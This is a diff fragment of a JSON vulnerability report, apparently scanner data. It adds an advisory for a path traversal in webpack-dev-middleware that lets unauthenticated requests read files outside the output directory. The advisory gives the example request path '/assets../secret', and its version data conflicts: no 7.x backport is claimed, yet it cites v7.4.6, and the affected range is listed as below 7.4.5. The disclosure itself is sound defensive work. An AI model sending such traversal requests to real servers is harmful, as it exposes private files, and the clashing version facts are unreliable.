+                        "CWE-22"                    ],
+                "description": "> [!IMPORTANT]\n> CVE-2026-76844 was assigned and published for this issue by VulnCheck on 2026-08-24 without prior coordination with the webpack maintainers or the OpenJS Foundation, which holds the CVE Numbering Authority scope for webpack projects. Neither the maintainers nor the OpenJS CNA were notified before publication, and no fix was available at that time. This advisory is the coordinated record produced by the webpack maintainers and the OpenJS Foundation CNA.\n\n### Impact\n\n`webpack-dev-middleware` resolves a request to a local file in `getFilenameFromUrl`. When the configured `publicPath` has no trailing slash (for example `\/assets`), a request that shares that prefix without being under it (for example `\/assets..\/secret`) still passes the containment check, and the `..` guard does not catch it because it runs on the path before the `publicPath` prefix is stripped. The stripped remainder then escapes the configured output directory once joined, so an unauthenticated request can read files outside the output root. Applications serving `webpack-dev-middleware` (directly or via `webpack-dev-server`) with a `publicPath` that does not end in a slash are affected. A development server reachable on the network can be attacked with a single request and no victim interaction.\n\n### Patches\n\nPatched in `webpack-dev-middleware` 8.3.0. There is no backport to the 5.x, 6.x, or 7.x lines; users on those lines should upgrade to 8.3.0 or later.\n\n### Workarounds\n\nConfigure `publicPath` with a trailing slash (for example `\/assets\/` instead of `\/assets`), or upgrade to a patched version.\n\n### References\n\n- [CVE-2024-29180](https:\/\/www.cve.org\/CVERecord?id=CVE-2024-29180) ([GHSA-wr3j-pwj9-hqq6](https:\/\/github.com\/webpack\/webpack-dev-middleware\/security\/advisories\/GHSA-wr3j-pwj9-hqq6)), the earlier path traversal in the same component that this issue bypasses.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/commit\/13344e78b26d88fe9b7c8381a3860e248a52359b","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/commit\/13344e78b26d88fe9b7c8381a3860e248a52359b"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/releases\/tag\/v7.4.6","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/releases\/tag\/v7.4.6"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/pull\/2404","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/pull\/2404"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/blob\/v8.1.1\/src\/middleware.js","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/blob\/v8.1.1\/src\/middleware.js"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/security\/advisories\/GHSA-g84c-rxfj-3j2c","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/security\/advisories\/GHSA-g84c-rxfj-3j2c"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/www.vulncheck.com\/advisories\/webpack-dev-middleware-path-traversal-via-offset-slice-on-a-non-slash-terminated-publicpath","name": "https:\/\/www.vulncheck.com\/advisories\/webpack-dev-middleware-path-traversal-via-offset-slice-on-a-non-slash-terminated-publicpath"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-wr3j-pwj9-hqq6","name": "https:\/\/github.com\/advisories\/GHSA-wr3j-pwj9-hqq6"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/releases\/tag\/v8.3.0","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/releases\/tag\/v8.3.0"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-g84c-rxfj-3j2c","name": "https:\/\/github.com\/advisories\/GHSA-g84c-rxfj-3j2c"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-76844","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-76844"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/commit\/cefccbac330c29052fc6dffe85fd292ea2ac782b","name": "https:\/\/github.com\/webpack\/webpack-dev-middleware\/commit\/cefccbac330c29052fc6dffe85fd292ea2ac782b"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:webpack-dev-middleware:\\<7.4.5:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
                 "source": "NPM",
                 "name": "GHSA-wr3j-pwj9-hqq6",
 "unscored": "true", "severity" : "high",
